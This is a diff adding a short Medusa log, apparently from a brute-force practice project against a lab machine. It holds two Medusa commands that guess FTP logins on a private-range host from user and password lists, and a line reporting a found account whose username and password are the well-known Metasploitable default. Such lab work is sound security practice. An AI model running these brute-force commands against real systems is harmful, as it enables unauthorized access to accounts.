@@ -1,0 +1,6 @@
+# Medusa v.2.3 (2026-12-18 18:42:14)
+# medusa -h 192.168.56.101 -n 21 -U user.txt -P pass.txt -M fpt -t 6 -O /home/ghost/projeto-forca-bruta/resultados/ftp.txt 
+# Medusa v.2.3 (2026-12-18 18:42:52)
+# medusa -h 192.168.56.101 -n 21 -U user.txt -P pass.txt -M ftp -t 6 -O /home/ghost/projeto-forca-bruta/resultados/ftp.txt 
+2026-12-18 18:42:55 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+# Medusa has finished (2026-12-18 18:43:01).
